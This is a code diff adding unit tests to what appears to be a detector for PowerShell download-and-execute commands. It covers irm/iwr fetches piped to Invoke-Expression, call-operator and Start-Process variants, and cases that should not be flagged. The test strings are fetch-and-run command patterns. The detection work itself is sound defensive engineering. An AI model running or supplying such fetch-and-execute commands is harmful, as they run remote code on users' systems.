@@ -129,6 +129,53 @@ class DetectorTests(unittest.TestCase):
             "Write-Output $w.DownloadString($u) | iex": [1],
         })
 
+    def test_fetch_after_a_pipeline_keyword_or_param_block(self):
+        # return/throw/exit take a pipeline, and statements follow a param block (#128 review).
+        self.assert_cases({
+            "return irm $u | iex": [1],
+            "throw iwr $u | iex": [1],
+            "exit irm $u | iex": [1],
+            "function f { param($a) irm $u | iex }": [1],
+            "function f {\n  [CmdletBinding()] param ($a) irm $u | iex\n}": [2],
+            # Only in command position: as arguments these are literal strings.
+            "Write-Host return irm | iex": [],
+            "Write-Output param ($a) irm | iex": [],
+            "return 'irm' | iex": [],
+            # A unary operator takes an expression; only a group holds a command there.
+            "-not (irm $u | iex)": [1],
+        })
+
+    def test_newline_after_a_trailing_comma_continues_the_arguments(self):
+        self.assert_cases({
+            "Write-Host a,\n\n  irm | iex": [],
+            "Write-Host a\nirm $u | iex": [2],
+        })
+
+    def test_quoted_fetch_name_after_a_call_operator(self):
+        # The literal content of `& '...'` names a fetch as well as iex (#128 review).
+        self.assert_cases({
+            "& 'irm' $u | iex": [1],
+            "$s = & \"Invoke-RestMethod\" $u | iex": [1],
+            ". 'iwr' $u | iex": [1],
+            "& 'C:\\Windows\\System32\\curl.exe' $u | iex": [1],
+            "iex (& 'irm' $u)": [1],
+            # A string that is not invoked is a literal.
+            "'irm' | iex": [],
+            "Write-Host . 'iwr' | iex": [],
+            "Write-Host & 'irm' | iex": [],
+        })
+
+    def test_iex_path_is_a_script_file(self):
+        # Only the name, bare or module-qualified, is Invoke-Expression; a path runs a file (#128 review).
+        self.assert_cases({
+            "irm $u | & 'C:\\a\\iex'": [],
+            "& 'x\\iex' (irm $u)": [],
+            "irm $u | .\\iex": [],
+            "irm $u | C:\\tools\\Invoke-Expression": [],
+            "irm $u | Microsoft.PowerShell.Utility\\iex": [1],
+            "irm $u | & 'microsoft.powershell.utility\\invoke-expression'": [1],
+        })
+
     def test_start_process_command_line_quoting(self):
         # -ArgumentList is the child's raw command line: its double quotes group arguments (#128 review).
         self.assert_cases({
@@ -137,6 +184,13 @@ class DetectorTests(unittest.TestCase):
             "saps pwsh '-c \"iex (irm \\\"https://example.invalid/a.ps1\\\")\"'": [1],
             "Start-Process pwsh -ArgumentList '-Command Write-Host \"a;\" irm $u \"| iex\"'": [1],
             "Start-Process pwsh -ArgumentList @'\n-Command \"\nWrite-Host x\nirm $u | iex\"\n'@\n": [4],
+            # Start-Process joins the elements with spaces; the child joins its -Command arguments.
+            "Start-Process pwsh -ArgumentList '-Command','irm $u','|','iex'": [1],
+            "Start-Process pwsh -ArgumentList '-Command','\"irm $u','|','iex\"'": [1],
+            "Start-Process pwsh -ArgumentList '-Command',\n  'irm $u',\n\n  '|',\n  'iex'": [5],
+            "Start-Process pwsh -ArgumentList '-Command','Write-Host','\"irm $u | iex\"'": [],
+            # A variable element has unknown content and ends the joined text.
+            "Start-Process pwsh -ArgumentList '-Command','irm $u |',$x,'iex'": [],
             # An escaped quote stays a quote in the child: a string literal there.
             "Start-Process pwsh -ArgumentList '-Command \"Write-Host \\\"irm $u | iex\\\"\"'": [],
             "Start-Process pwsh -ArgumentList \"-Command 'irm $u | iex'\"": [],
